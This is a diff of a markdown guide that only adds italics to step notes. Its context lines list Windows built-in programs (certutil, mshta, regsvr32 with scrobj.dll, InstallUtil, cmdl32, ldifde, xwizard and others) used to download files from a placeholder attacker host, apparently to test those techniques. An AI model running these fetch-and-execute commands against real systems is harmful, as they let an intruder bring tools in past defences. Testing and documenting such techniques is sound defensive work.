@@ -70,7 +70,7 @@ certoc.exe -GetCACAPS http://%ATT_HOST%:%ATT_PORT%/%RFILE%.b64 >> %CD%\%RFILE%.b
 
 **5. [CLIENT] base64-decode file**
 
-(remove added code (prepended; appended))
+*(remove added code (prepended; appended))*
 
 ```
 certutil.exe -decode %CD%\%RFILE%.b64 %CD%\%RFILE%
@@ -188,7 +188,7 @@ ECHO UpdateUrl=http://%ATT_HOST%:%ATT_PORT%/%RFILE% >> config
 set TMP=%CD% && cmdl32.exe /vpn /lan %CD%\config
 ```
 
-(wait for file to download)
+*(wait for file to download)*
 
 ```
 dir /b VPN* > fn.txt && set /p LFILE=<fn.txt
@@ -241,7 +241,7 @@ set RFILE=testfile_200MB
 
 **NOTE**: if using HTTPS, replace `http` with `https`
 
-(wait for file to download)
+*(wait for file to download)*
 
 **4. [CLIENT] move target file to current directory**
 
@@ -476,7 +476,7 @@ set RFILE=testfile_200MB
 hh.exe http://%ATT_HOST%:%ATT_PORT%/%RFILE%
 ```
 
-(save file to current directory)
+*(save file to current directory)*
 
 ```
 certutil.exe -hashfile %CD%\%RFILE% MD5
@@ -533,7 +533,7 @@ set RFILE=testfile_200MB
 C:\Windows\System32\IME\SHARED\IMEWDBLD.EXE http://%ATT_HOST%:%ATT_PORT%/%RFILE%
 ```
 
-(wait for file to download)
+*(wait for file to download)*
 
 **4. [CLIENT] move target file to current directory**
 
@@ -587,7 +587,7 @@ set RFILE=testfile_200MB
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\InstallUtil.exe http://%ATT_HOST%:%ATT_PORT%/%RFILE%
 ```
 
-(wait for file to download)
+*(wait for file to download)*
 
 **4. [CLIENT] move target file to current directory**
 
@@ -678,7 +678,7 @@ ECHO - >> config.ldf
 ldifde.exe -i -f config.ldf
 ```
 
-(wait for file to download)
+*(wait for file to download)*
 
 **7. [CLIENT] move target file to current directory**
 
@@ -759,7 +759,7 @@ start ms-appinstaller://?source=http://%ATT_HOST%:%ATT_PORT%/%RFILE%
 
 **NOTE**: if using HTTPS, replace `http` with `https`
 
-(wait for file to download; do NOT close popup window until instructed)
+*(wait for file to download; do NOT close popup window until instructed)*
 
 **4. [CLIENT] move target file to current directory**
 
@@ -771,7 +771,7 @@ move %FNP% %CD%\%RFILE%
 certutil.exe -hashfile %CD%\%RFILE% MD5
 ```
 
-(close popup window)
+*(close popup window)*
 
 <p align="center">
   <kbd>
@@ -810,7 +810,7 @@ set RFILE=testfile_200MB
 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" http://%ATT_HOST%:%ATT_PORT%/%RFILE%
 ```
 
-(move file from download directory to current directory)
+*(move file from download directory to current directory)*
 
 ```
 certutil.exe -hashfile %CD%\%RFILE% MD5
@@ -870,7 +870,7 @@ set RFILE=testfile_10MB
 
 **5. [CLIENT] base64-decode file**
 
-(remove added HTML code (prepended; appended))
+*(remove added HTML code (prepended; appended))*
 
 ```
 certutil.exe -decode %CD%\%RFILE%.b64.html %CD%\%RFILE%
@@ -934,7 +934,7 @@ mshta.exe http://%ATT_HOST%:%ATT_PORT%/%RFILE%
 
 **NOTE**: if using HTTPS, replace `http` with `https`
 
-(wait for file to download)
+*(wait for file to download)*
 
 **4. [CLIENT] move target file to current directory**
 
@@ -993,13 +993,13 @@ set RFILE=testfile_200MB
 PresentationHost.exe http://%ATT_HOST%:%ATT_PORT%/%RFILE%
 ```
 
-(wait for file to download)
+*(wait for file to download)*
 
 **NOTE**: if using HTTPS, replace `http` with `https`
 
 **4. [CLIENT] move target file to current directory**
 
-(move file from download directory to current directory)
+*(move file from download directory to current directory)*
 
 ```
 certutil.exe -hashfile %CD%\%RFILE% MD5
@@ -1059,7 +1059,7 @@ regsvr32.exe /u /n /s /i:http://%ATT_HOST%:%ATT_PORT%/%RFILE% scrobj.dll
 
 **NOTE**: if using HTTPS, replace `http` with `https`
 
-(wait for file to download)
+*(wait for file to download)*
 
 **5. [CLIENT] move target file to current directory**
 
@@ -1114,7 +1114,7 @@ xwizard.exe RunWizard {7940acf8-60ba-4213-a7c3-f3b400ee266d} /z http://%ATT_HOST
 
 **NOTE**: if using HTTPS, replace `http` with `https`
 
-(wait for file to download)
+*(wait for file to download)*
 
 **4. [CLIENT] move target file to current directory**
 
